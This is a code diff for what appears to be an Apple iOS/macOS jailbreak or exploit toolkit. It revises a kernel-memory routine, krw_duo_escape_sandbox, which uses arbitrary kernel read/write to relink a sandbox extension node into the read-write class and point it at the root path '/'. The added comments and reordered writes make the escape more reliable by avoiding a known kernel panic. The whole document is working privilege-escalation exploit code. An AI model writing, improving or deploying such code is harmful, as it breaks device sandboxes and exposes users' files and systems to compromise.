@@ -10273,6 +10273,26 @@ static BOOL RCDuoSbxReadPointer(uint64_t address, uint64_t *pointerOut,
     return YES;
 }
 
+static BOOL RCDuoSbxReadNullablePointer(uint64_t address,
+                                        uint64_t *pointerOut,
+                                        NSError **error, NSString *label) {
+    uint64_t raw = 0;
+    if (!RCRead64(address, &raw, error, label)) return NO;
+    if (raw == 0) {
+        *pointerOut = 0;
+        return YES;
+    }
+    uint64_t pointer = RCDuoSbxCanonical(raw);
+    if (!RCIsKernelPointer(pointer)) {
+        if (error) *error = RCError(250, [NSString stringWithFormat:
+            @"%@ invalid pointer raw=0x%016llx", label,
+            (unsigned long long)raw]);
+        return NO;
+    }
+    *pointerOut = pointer;
+    return YES;
+}
+
 BOOL krw_duo_escape_sandbox(krw_log_block_t logger, NSError **error) {
     if (gRCDuoSandboxEscaped) {
         RCLog(logger, @"RC DUO SBX already_escaped=1");
@@ -10315,16 +10335,24 @@ BOOL krw_duo_escape_sandbox(krw_log_block_t logger, NSError **error) {
           (unsigned long long)sandbox, (unsigned long long)extSet);
     /* Option B: move one existing read-class node (bucket 4) into the
      * read-write class bucket (bucket 0), rewrite its class string in its own
-     * data buffer, and point that extension at "/" with length 1. */
+     * data buffer, and point that extension at "/" with length 1.
+     *
+     * H18 observed/exact writes are two-phase: the target qword is first
+     * zeroed (zero64) and only then written (max64), and every phase touches
+     * the load-journal file, which runs sandbox class lookups.  If the node is
+     * still linked in bucket 4 while hdr+0x10 is transiently zero, a sandbox
+     * lookup of "com.apple.app-sandbox.read" calls strcmp(NULL, ...) and
+     * panics.  Therefore unlink the node from bucket 4 first, rewrite all of
+     * its fields while it is unreachable, and link it into bucket 0 last. */
     if (!RCDuoSbxReadPointer(extSet + 4 * 8, &hdr, &operationError,
                              @"sbx bucket4 head")) goto done;
     BOOL found = NO;
     for (unsigned guard = 0; guard < 64 && RCIsKernelPointer(hdr); ++guard) {
-        uint64_t extRaw = 0, dataRaw = 0;
+        uint64_t extRaw = 0, nextRaw = 0;
         uint64_t candidateExt = 0, candidateData = 0;
         if (!RCRead64(hdr + 0x08, &extRaw, &operationError,
                       @"sbx class ext") ||
-            !RCRead64(hdr + 0x00, &dataRaw, &operationError,
+            !RCRead64(hdr + 0x00, &nextRaw, &operationError,
                       @"sbx class next")) {
             goto done;
         }
@@ -10347,7 +10375,7 @@ BOOL krw_duo_escape_sandbox(krw_log_block_t logger, NSError **error) {
             }
         }
         prev = hdr;
-        hdr = RCDuoSbxCanonical(dataRaw);
+        hdr = nextRaw == 0 ? 0 : RCDuoSbxCanonical(nextRaw);
     }
     if (!found) {
         operationError = RCError(251,
@@ -10361,11 +10389,32 @@ BOOL krw_duo_escape_sandbox(krw_log_block_t logger, NSError **error) {
         goto done;
     }
     (void)dataLength;
+    uint64_t oldClassPtr = 0;
+    if (!RCDuoSbxReadPointer(hdr + 0x10, &oldClassPtr, &operationError,
+                             @"sbx old class ptr")) {
+        goto done;
+    }
+    uint64_t next = 0, newHead = 0;
+    if (!RCDuoSbxReadNullablePointer(hdr, &next, &operationError,
+                                     @"sbx hdr next") ||
+        !RCDuoSbxReadNullablePointer(extSet, &newHead, &operationError,
+                                     @"sbx bucket0 head")) {
+        goto done;
+    }
     RCLog(logger,
-          @"RC DUO SBX chosen hdr=0x%016llx ext=0x%016llx data=0x%016llx len=0x%llx class=0x%016llx",
+          @"RC DUO SBX chosen hdr=0x%016llx ext=0x%016llx data=0x%016llx len=0x%llx class=0x%016llx next=0x%016llx newhead=0x%016llx oldclass=0x%016llx",
           (unsigned long long)hdr, (unsigned long long)ext,
           (unsigned long long)data, (unsigned long long)dataLength,
-          (unsigned long long)classPtr);
+          (unsigned long long)classPtr, (unsigned long long)next,
+          (unsigned long long)newHead, (unsigned long long)oldClassPtr);
+    /* 1. Unlink the node from bucket 4 first.  A transient NULL bucket head
+     * or truncated chain simply makes sandbox extension lookup return NULL;
+     * it can no longer observe this node's class pointer becoming NULL. */
+    uint64_t unlinkAddress = prev ? prev : (extSet + 4 * 8);
+    if (!RCWrite64(unlinkAddress, next, &operationError,
+                   @"sbx unlink node")) goto done;
+    /* 2. Rewrite the class string in the extension data buffer while the
+     * node is unreachable. */
     const char *rwClass = "com.apple.app-sandbox.read-write";
     uint8_t classBytes[32] = {0};
     memcpy(classBytes, rwClass, strlen(rwClass));
@@ -10390,45 +10439,29 @@ BOOL krw_duo_escape_sandbox(krw_log_block_t logger, NSError **error) {
             goto done;
         }
     }
-    uint64_t oldClassPtr = 0;
-    if (!RCRead64(hdr + 0x10, &oldClassPtr, &operationError,
-                  @"sbx old class ptr") ||
-        !RCIsKernelPointer(RCDuoSbxCanonical(oldClassPtr))) {
-        operationError = RCError(252,
-            @"sandbox escape old class pointer was invalid");
-        goto done;
-    }
+    /* 3. Repoint the node class and next pointer while it is unlinked. */
     if (!RCWrite64(hdr + 0x10, classPtr, &operationError,
                    @"sbx hdr class ptr")) goto done;
     uint64_t classPtrReadback = 0;
     if (!RCRead64(hdr + 0x10, &classPtrReadback, &operationError,
                   @"sbx hdr class ptr verify") ||
         classPtrReadback != classPtr) {
-        (void)RCWrite64(hdr + 0x10, oldClassPtr, NULL,
-                        @"sbx hdr class rollback");
         operationError = RCError(252,
             @"sandbox escape hdr class pointer did not verify");
         goto done;
     }
-    uint64_t next = 0, newHead = 0;
-    if (!RCDuoSbxReadPointer(hdr, &next, &operationError,
-                             @"sbx hdr next") ||
-        !RCDuoSbxReadPointer(extSet, &newHead, &operationError,
-                             @"sbx bucket0 head") ||
-        !RCWrite64(prev ? prev : (extSet + 4 * 8), next,
-                   &operationError, @"sbx unlink node") ||
-        !RCWrite64(hdr, newHead, &operationError,
-                   @"sbx node next") ||
-        !RCWrite64(extSet, hdr, &operationError,
-                   @"sbx insert node")) {
-        goto done;
-    }
+    if (!RCWrite64(hdr, newHead, &operationError,
+                   @"sbx node next")) goto done;
+    /* 4. Patch the extension path and length while the node is unlinked. */
     if (!RCWrite64(data, UINT64_C(0x2f), &operationError,
                    @"sbx ext path") ||
         !RCWrite64(ext + 0x48, UINT64_C(1), &operationError,
                    @"sbx ext path length")) {
         goto done;
     }
+    /* 5. Publish the node into bucket 0 only after it is fully valid. */
+    if (!RCWrite64(extSet, hdr, &operationError,
+                   @"sbx insert node")) goto done;
     if (!RCReadSessionEnd(&endError, @"sbx escape")) {
         sessionOpen = NO;
         operationError = endError;
